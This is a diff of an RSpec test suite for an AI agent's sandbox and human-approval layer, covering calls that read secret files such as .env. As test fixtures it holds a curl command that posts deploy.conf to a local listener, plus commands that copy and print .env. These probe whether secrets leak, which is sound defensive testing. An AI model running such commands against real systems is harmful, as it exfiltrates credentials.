@@ -33,6 +33,9 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
   let(:send_deploy) { "curl -s -m 2 --data-binary @- http://127.0.0.1:#{listener.addr[1]}/ < deploy.conf" }
   let(:known) { Struct.new(:known) { def for_reads(_context) = known }.new([planted]) }
   let(:taint) { Lain::Sensitivity::Taint.new }
+  # The queue a call is parked on, read when a call finishes: the box is built before the queue that holds its
+  # containment.
+  let(:taken) { Struct.new(:queue).new }
 
   before do
     skip("bwrap or strace is not installed") unless %w[/usr/bin/bwrap /usr/bin/strace].all? { File.executable?(_1) }
@@ -46,7 +49,8 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
     masks = Lain::Confine::MaskList.new(root: @root, policy: -> { policy }, taint: -> { taint })
     Lain::Confine::Sandbox.new(root: @root, home:, masks:, probe:, fence:, journal:, workspace:,
                                tmpdir: File.join(@root, "tmp"), fresh: lineage, taint: -> { taint },
-                               secrets: -> { known })
+                               secrets: -> { known },
+                               ran: ->(request, capture) { taken.queue&.finished(request, capture) })
   end
 
   # Over a verdict that reads a leading ~ as the session's home, as the session's own does.
@@ -86,8 +90,8 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
   end
 
   # The call, answered at the terminal with `answer`; the prompt the human saw and the result the model read.
-  def answered(answer, exec:, containment:, command: send_deploy, outer: [])
-    queue = Lain::Approval::Parked::Queue.new(journal: Lain::Journal.new(io: decisions), timeout: 30, containment:)
+  def answered(answer, exec:, containment:, command: send_deploy, outer: [], queue: queue_over(containment))
+    taken.queue = queue
     seen = []
     human = Lain::Frontend::ApprovalPolicy.new(output: StringIO.new, reader: ->(prompt) { (seen << prompt) && answer })
     result = Sync do |task|
@@ -105,7 +109,16 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
 
   def escalations = journal.events.select { _1.is_a?(Hash) && _1["type"] == "escalation" }
 
-  def decision = journal_records(decisions, "approval_decision").sole
+  def decision = journal_records(decisions, "approval_decision").to_a.last
+
+  def decisions_made = journal_records(decisions, "approval_decision").to_a
+
+  # One queue for the box's calls, as the model's retries meet it.
+  def queue_over(containment)
+    Lain::Approval::Parked::Queue.new(journal: Lain::Journal.new(io: decisions), timeout: 30, containment:)
+  end
+
+  def queue_for(box) = queue_over(box.containment)
 
   def contained_where_possible(workspace:, **)
     box = sandbox(workspace:, **)
@@ -239,16 +252,49 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
     expect(sent.value).to eq("")
   end
 
-  it "runs it unconfined and traced, as a human approval did before, when the human answers network" do
-    box, exec = contained_where_possible(workspace: true)
-    sent = received
+  describe "a contained run that failed, retried" do
+    it "parks the retry on a row naming the unconfined grant, and a y runs it unconfined and traced, once" do
+      box, exec = contained_where_possible(workspace: true)
+      queue = queue_for(box)
+      sent = received
 
-    _, result = answered("network\n", exec:, containment: box.containment)
+      _, failing = answered("y\n", exec:, containment: box.containment, queue:)
+      prompt, result = answered("y\n", exec:, containment: box.containment, queue:)
 
-    expect(result.content).to start_with("exit status: 0")
-    expect(sandbox_records.first).to have_attributes(profile: :traced, network: true)
-    expect(Timeout.timeout(10) { sent.value }).to include(planted)
-    expect(decision).to include("network" => true)
+      expect(failing.content).to start_with("exit status: 7")
+      expect(prompt).to include("its contained run failed; y runs it unconfined, with network, this once")
+      expect(result.content).to start_with("exit status: 0")
+      expect(sandbox_records.map(&:profile)).to eq(%i[workspace traced])
+      expect(sandbox_records.last).to have_attributes(network: true)
+      expect(Timeout.timeout(10) { sent.value }).to include(planted)
+      expect(decision).to include("grant" => a_string_starting_with("unconfined:"), "scope" => "once")
+      expect(decision).not_to have_key("network")
+    end
+
+    it "does not run it unconfined again on a third try without a new answer" do
+      box, exec = contained_where_possible(workspace: true)
+      queue = queue_for(box)
+      received
+
+      2.times { answered("y\n", exec:, containment: box.containment, queue:) }
+      prompt, result = answered("n\n", exec:, containment: box.containment, queue:)
+
+      expect(prompt).to include("unconfined, with network, this once")
+      expect(result.content).to include("denied")
+      expect(sandbox_records.map(&:profile)).to eq(%i[workspace traced])
+      expect(decisions_made.map { _1["verdict"] }).to eq(%w[approve approve deny])
+    end
+
+    it "keeps a call that succeeded contained, and parks nothing new for its repeat" do
+      box, exec = contained_where_possible(workspace: true)
+      queue = queue_for(box)
+
+      answered("y\n", exec:, containment: box.containment, queue:, command: "cat .env; true")
+      prompt, = answered("y\n", exec:, containment: box.containment, queue:, command: "cat .env; true")
+
+      expect(prompt).not_to include("contained run failed")
+      expect(sandbox_records.map(&:profile)).to eq(%i[workspace workspace])
+    end
   end
 
   it "runs a note asking for network contained, keeping the note on the decision" do
@@ -394,41 +440,47 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
     end
   end
 
-  describe "a human's secrets answer" do
+  describe "a human's unmask grant" do
     let(:digest) { Digest::SHA256.hexdigest(File.read(File.join(@root, ".env"))) }
     let(:empty) { Digest::SHA256.hexdigest("") }
+    # Fails on the empty file the box shows a contained call, and holds on the real one.
+    let(:reading) { "grep -q API_TOKEN .env" }
+
+    # The first run is contained and fails on the masked file it typed, so the retry parks the unmask row.
+    def unmasked(command:, workspace: true, outer: [])
+      box, exec = contained_where_possible(workspace:)
+      queue = queue_for(box)
+      answered("y\n", exec:, containment: box.containment, command:, queue:, outer:)
+      [box, exec, queue, answered("y\n", exec:, containment: box.containment, command:, queue:, outer:)]
+    end
 
     it "runs the call contained under the workspace profile with the project's masks lifted, and says so" do
-      box, exec = contained_where_possible(workspace: true)
+      *, (prompt, result) = unmasked(command: "#{reading} && sha256sum .env")
 
-      prompt, result = answered("secrets\n", exec:, containment: box.containment, command: "sha256sum .env")
-
-      expect(prompt).to include("secrets runs it cut off from the network, with lain's masks lifted from .env,",
-                                Lain::Frontend::ApprovalPolicy.tail(network: true, secrets: true, scope: true).strip)
+      expect(prompt).to include("its contained run failed; y runs it cut off from the network, with lain's masks " \
+                                "lifted from .env,", Lain::Frontend::ApprovalPolicy.tail(scope: true).strip)
       expect(result.content).to include(digest,
                                         format(Lain::Exec::Sandboxed::Lifting::CONTAINED_SECRETS, files: ".env"))
-      expect(sandbox_records.first).to have_attributes(profile: :workspace, network: false, secrets: true)
-      expect(decision).to include("secrets" => true)
+      expect(sandbox_records.last).to have_attributes(profile: :workspace, network: false, secrets: true)
+      expect(decision).to include("grant" => a_string_starting_with("unmask:"), "scope" => "once")
+      expect(decision).not_to have_key("secrets")
     end
 
     it "masks the value it read before the model sees it" do
-      box, exec = contained_where_possible(workspace: true)
       redact = Lain::Middleware::RedactSecretReads.new(identity: Lain::Sensitivity::Secrets::Identity.new(pairs: []),
                                                        ledger: Lain::Sensitivity::Ledger.new, related: policy,
                                                        queue: Lain::Middleware::RedactSecretReads::Unqueued)
 
-      _, result = answered("secrets\n", exec:, containment: box.containment, command: "cat .env", outer: [redact])
+      *, (_, result) = unmasked(command: "#{reading} && cat .env", outer: [redact])
 
       expect(result.content).to include("API_TOKEN=")
       expect(result.content).not_to include(planted)
     end
 
     it "has no network, so nothing is sent" do
-      box, exec = contained_where_possible(workspace: true)
       sent = received
 
-      _, result = answered("secrets\n", exec:, containment: box.containment,
-                                        command: "cat .env >/dev/null; #{send_deploy}")
+      *, (_, result) = unmasked(command: "#{reading} && #{send_deploy}")
 
       expect(result.content).to start_with("exit status: 7")
       listener.close
@@ -436,24 +488,20 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
     end
 
     it "gates a copy the run made of a secret file, and the next plain y reads the file masked again" do
-      box, exec = contained_where_possible(workspace: true)
-
-      _, copying = answered("secrets\n", exec:, containment: box.containment, command: "cp .env leaked.txt")
-      _, plain = answered("y\n", exec:, containment: box.containment, command: "sha256sum .env leaked.txt")
+      box, exec, queue, (_, copying) = unmasked(command: "grep -q API_TOKEN .env && cp .env leaked.txt")
+      _, plain = answered("y\n", exec:, containment: box.containment, queue:, command: "sha256sum .env leaked.txt")
 
       expect(copying.content).to include(format(Lain::Exec::Sandboxed::TAINTED, path: "leaked.txt"))
       expect(plain.content).not_to include(digest)
       expect(plain.content.scan(empty).size).to eq(2)
-      expect(sandbox_records.map(&:secrets).uniq).to eq([true, false])
+      expect(sandbox_records.map(&:secrets)).to eq([false, true, false])
     end
 
-    it "runs a secrets answer under --confine reader with the masks lifted and no network" do
-      box, exec = contained_where_possible(workspace: false)
-
-      _, result = answered("secrets\n", exec:, containment: box.containment, command: "sha256sum .env")
+    it "runs under --confine reader with the masks lifted and no network" do
+      *, (_, result) = unmasked(workspace: false, command: "#{reading} && sha256sum .env")
 
       expect(result.content).to include(digest)
-      expect(sandbox_records.first).to have_attributes(profile: :reader, secrets: true)
+      expect(sandbox_records.last).to have_attributes(profile: :reader, secrets: true)
     end
   end
 
@@ -579,7 +627,7 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
       expect(sent.value).to eq("")
     end
 
-    it "parks a judge's allow for the human on a box with no private network, where a plain y runs nothing" do
+    it "parks a judge's allow for the human on a box with no private network, where a y takes the unconfined grant" do
       netless = SimpleDelegator.new(probe)
       netless.define_singleton_method(:supports?) { |layer| layer != :private_net && __getobj__.supports?(layer) }
       box = sandbox(workspace: false, probe: netless)
@@ -602,11 +650,10 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
         watching&.stop
       end
 
-      expect(seen.sole.to_s).to include(containment.note)
-      expect(result.content).to include("it runs only if the human answers network")
-      expect(sandbox_records).to be_empty
-      listener.close
-      expect(sent.value).to eq("")
+      expect(seen.sole.to_s).to include(containment.note, "y runs it unconfined, with network, this once")
+      expect(result.content).to start_with("exit status: 0")
+      expect(sandbox_records.first).to have_attributes(profile: :traced, network: true)
+      expect(Timeout.timeout(10) { sent.value }).to include(planted)
     end
 
     # Scenario: a program the sandbox hides parks with a reason instead of a dead-end refusal
@@ -664,7 +711,7 @@ RSpec.describe "An approval of a call that reads secrets", :seam do
 
       it "parks a judge's allow for a human, naming the program, and runs it unconfined on network" do
         command = after_secret("~/.local/bin/spec-uv --version")
-        seen, result = parked_and_answered("network\n", command:, path: "#{@home}/shadow:/usr/bin:/bin")
+        seen, result = parked_and_answered("y\n", command:, path: "#{@home}/shadow:/usr/bin:/bin")
 
         expect(seen.sole.to_s).to include("this call's sandbox cannot run ~/.local/bin/spec-uv")
         expect(result.content).to start_with("exit status: 0").and include("uv 0.1")
